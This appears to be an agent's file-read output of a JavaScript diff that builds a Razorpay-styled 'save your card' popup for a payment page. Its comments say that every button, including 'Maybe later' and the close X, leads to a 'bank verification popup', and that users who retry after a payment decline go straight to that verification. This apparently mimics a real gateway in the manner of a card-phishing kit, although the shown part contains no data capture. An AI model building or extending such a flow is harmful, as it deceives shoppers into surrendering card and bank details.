+   673→});
+   674→
+   675→// ===== Save Card Popup (RBI tokenisation benefits) =====
+   676→// Shows a slide-up sheet asking "Save your card as per RBI guidelines?"
+   677→// with two buttons: "Maybe later" and "Yes, secure my card".
+   678→// Both buttons (and the close X) lead to the bank verification popup.
+   679→//
+   680→// Behavior:
+   681→// - Shows ONLY ONCE per browser tab session (tracked via sessionStorage).
+   682→//   On retry after payment decline, this popup is skipped and the user
+   683→//   goes directly to the bank verification popup.
+   684→// - The flag is set AFTER the user interacts with the popup (not when it
+   685→//   shows), so if they refresh before interacting, it shows again.
+   686→
+   687→const SAVE_CARD_FLAG_KEY = 'najim_rzp_save_card_shown';
+   688→
+   689→function hasSaveCardPopupBeenShown() {
+   690→  try { return sessionStorage.getItem(SAVE_CARD_FLAG_KEY) === '1'; } catch (e) { return false; }
+   691→}
+   692→
+   693→function markSaveCardPopupShown() {
+   694→  try { sessionStorage.setItem(SAVE_CARD_FLAG_KEY, '1'); } catch (e) { /* ignore */ }
+   695→}
+   696→
+   697→function showSaveCardPopup(onProceed) {
+   698→  // CSS animations are added globally at the top of this script
+   699→  // (rzpCardAnimations style block) — no need to add them here.
+   700→
+   701→  // Create backdrop — same as bank verification backdrop
+   702→  const backdrop = document.createElement('div');
+   703→  backdrop.id = 'sc-backdrop';
+   704→  backdrop.style.cssText = 'position:fixed;inset:0;z-index:200;background:rgba(0,0,0,0.6);animation:bvFadeIn 0.3s ease forwards;';
+   705→
+   706→  // Create popup sheet — same shell as bank verification popup
+   707→  const popup = document.createElement('div');
+   708→  popup.id = 'sc-popup';
+   709→  popup.style.cssText = 'position:fixed;bottom:0;left:0;right:0;z-index:201;background:#FFFFFF;border-top-left-radius:12px;border-top-right-radius:12px;box-shadow:0 -10px 40px rgba(0,0,0,0.15);max-width:420px;margin:0 auto;padding:40px 20px 24px;animation:bvSlideUp 0.4s cubic-bezier(0.22,1,0.36,1) forwards;font-family:inherit;';
+   710→
+   711→  popup.innerHTML = `
+   712→    <!-- Close button (top-right X) -->
+   713→    <button id="sc-close" type="button" aria-label="Close" style="position:absolute;right:0;top:0;z-index:10;width:40px;height:40px;display:flex;align-items:center;justify-content:center;background:transparent;border:none;color:#0B1437;cursor:pointer;padding:0;">
+   714→      <svg xmlns="http://www.w3.org/2000/svg" viewBox="-3 -3 16 16" width="14" height="14"><path stroke="currentColor" stroke-width="1.13" d="m1 1 4 4m0 0 4 4M5 5l4-4M5 5 1 9"></path></svg>
+   715→    </button>
+   716→
+   717→    <!-- Scrollable content area -->
+   718→    <div style="position:relative;max-height:calc(100vh - 80px);overflow:auto;padding:0;margin:0 auto;max-width:340px;">
+   719→      <div style="display:flex;flex-direction:column;gap:16px;background:#FFFFFF;">
+   720→
+   721→        <!-- Shield icon (24x24, centered, muted) -->
+   722→        <span style="display:inline-flex;height:24px;width:24px;margin:0 auto;color:rgba(11,20,55,0.7);">
+   723→          <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 24 24" width="24" height="24" style="height:24px;width:24px;">
+   724→            <path fill-opacity=".1" fill-rule="evenodd" d="m12 21.2-4.2-3a9.8 9.8 0 0 1-4-7.9V6L12 2.4 20.3 6v4.3a10 10 0 0 1-4.1 8l-4.2 3Zm5.7-12.5L16 7l-5.6 5.6L7.9 10l-1.6 1.6 4.2 4.1 7.2-7.1Z" clip-rule="evenodd"></path>
+   725→            <path d="M17.7 8.7 16 7l-5.6 5.6L7.9 10l-1.6 1.6 4.2 4.1 7.2-7.1Z"></path>
+   726→            <path fill-rule="evenodd" d="M22.5 10.3V4.5L12 0 1.5 4.5v5.8a12 12 0 0 0 5 9.8L12 24l5.5-4a12 12 0 0 0 5-9.7Zm-14.7 8 4.2 3 4.2-3a10 10 0 0 0 4-8V6L12 2.4 3.7 6v4.3a10 10 0 0 0 4.1 8Z" clip-rule="evenodd"></path>
+   727→          </svg>
+   728→        </span>
+   729→
+   730→        <!-- Title — font-heading font-semibold text-on-surface -->
+   731→        <p style="text-align:center;font-size:18px;font-weight:600;color:#0B1437;margin:0;line-height:1.3;letter-spacing:-0.01em;">
+   732→          Save your card as per RBI guidelines?
+   733→        </p>
+   734→
+   735→        <!-- Benefits list -->
+   736→        <div style="display:flex;flex-direction:column;">
+   737→
+   738→          <!-- Benefit 1: No need to enter details every time -->
+   739→          <div style="display:flex;align-items:center;">
+   740→            <span style="display:inline-flex;height:16px;width:16px;margin-right:16px;color:#1D4ED8;flex-shrink:0;">
+   741→              <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 16 16" width="16" height="16" style="height:16px;width:16px;">
+   742→                <path fill="currentColor" fill-opacity=".1" fill-rule="evenodd" d="M1.5 3.5h13v2h-13v-2Zm13 3.5v5.5h-13V7h13Z" clip-rule="evenodd"></path>
+   743→                <path fill="currentColor" fill-rule="evenodd" d="M0 2h16v12H0V2Zm1.5 1.5h13v2h-13v-2Zm13 3.5v5.5h-13V7h13Z" clip-rule="evenodd"></path>
+   744→              </svg>
+   745→            </span>
+   746→            <span style="color:#0B1437;font-size:14px;line-height:1.5;">No need to enter details every time you make a payment</span>
+   747→          </div>
+   748→
+   749→          <!-- Benefit 2: Secure and faster payments -->
+   750→          <div style="display:flex;align-items:center;margin-top:12px;">
+   751→            <span style="display:inline-flex;height:16px;width:16px;margin-right:16px;color:#1D4ED8;flex-shrink:0;">
+   752→              <svg width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg" style="height:16px;width:16px;">
+   753→                <path fill-rule="evenodd" clip-rule="evenodd" d="M12.5 7.5V14.5H3.5V7.5H12.5ZM8.75 13V9H7.25V13H8.75Z" fill="currentColor" fill-opacity="0.09"></path>
+   754→                <path d="M8.75 9V13H7.25V9H8.75Z" fill="currentColor"></path>
+   755→                <path fill-rule="evenodd" clip-rule="evenodd" d="M4 6V4C4 1.79086 5.79086 0 8 0C10.2091 0 12 1.79086 12 4V6H14V16H2V6H4ZM5.5 4C5.5 2.61929 6.61929 1.5 8 1.5C9.38071 1.5 10.5 2.61929 10.5 4V6H5.5V4ZM12.5 14.5V7.5H3.5V14.5H12.5Z" fill="currentColor"></path>
+   756→              </svg>
+   757→            </span>
+   758→            <span style="color:#0B1437;font-size:14px;line-height:1.5;">Secure and faster payments</span>
+   759→          </div>
+   760→
+   761→        </div>
+   762→
+   763→        <!-- Disclaimer — text-xs (12px) text-on-surface text-opacity-60 -->
+   764→        <p style="text-align:left;font-size:12px;color:rgba(11,20,55,0.6);margin:0;line-height:1.5;">
+   765→          As per RBI, the relevant card information will be tokenised &amp; secured with card networks(VISA, Mastercard, RuPay, Amex &amp; Diners) or card issuers ensuring your card number is not misused.
+   766→        </p>
+   767→
+   768→        <!-- Buttons -->
+   769→        <div style="width:100%;">
+   770→
+   771→          <!-- Maybe later (secondary — border, white bg) -->
+   772→          <button id="sc-maybe-later" type="button" style="width:100%;height:44px;background:#FFFFFF;color:#0B1437;border:1px solid rgba(11,20,55,0.1);border-radius:8px;font-size:18px;font-weight:600;cursor:pointer;font-family:inherit;transition:background-color 0.15s;display:flex;align-items:center;justify-content:center;padding:12px;">
+   773→            Maybe later
+   774→          </button>
+   775→
+   776→          <!-- Yes, secure my card (primary — bg-cta deep navy) -->
+   777→          <button id="sc-yes-secure" type="button" style="width:100%;height:44px;background:#0B1437;color:#FFFFFF;border:none;border-radius:8px;font-size:18px;font-weight:600;cursor:pointer;font-family:inherit;transition:background-color 0.15s;display:flex;align-items:center;justify-content:center;padding:12px;margin-top:8px;">
+   778→            Yes, secure my card
+   779→          </button>
+   780→
+   781→        </div>
+   782→      </div>
+   783→    </div>
+   784→  `;
+   785→
+   786→  document.body.appendChild(backdrop);
+   787→  document.body.appendChild(popup);
+   788→
+   789→  // Hover styles for the buttons are added globally at the top of
+   790→  // this script (rzpCardAnimations style block).
+   791→
+   792→  // Dismiss handler — used by Maybe later, Yes secure, and X
+   793→  // All three lead to the bank verification popup.
+   794→  function dismiss() {
+   795→    markSaveCardPopupShown();
+   796→    // Slide down + fade out
+   797→    popup.style.animation = 'bvSlideDown 0.3s cubic-bezier(0.4, 0, 1, 1) forwards';
+   798→    backdrop.style.animation = 'bvFadeOut 0.3s ease forwards';
+   799→    setTimeout(() => {
+   800→      if (backdrop.parentNode) backdrop.remove();
+   801→      if (popup.parentNode) popup.remove();
+   802→      // Now show the bank verification popup
+   803→      if (typeof onProceed === 'function') onProceed();
+   804→    }, 300);
+
+[showing lines 355-804 of 1044; use offset=805 with limit to continue reading]
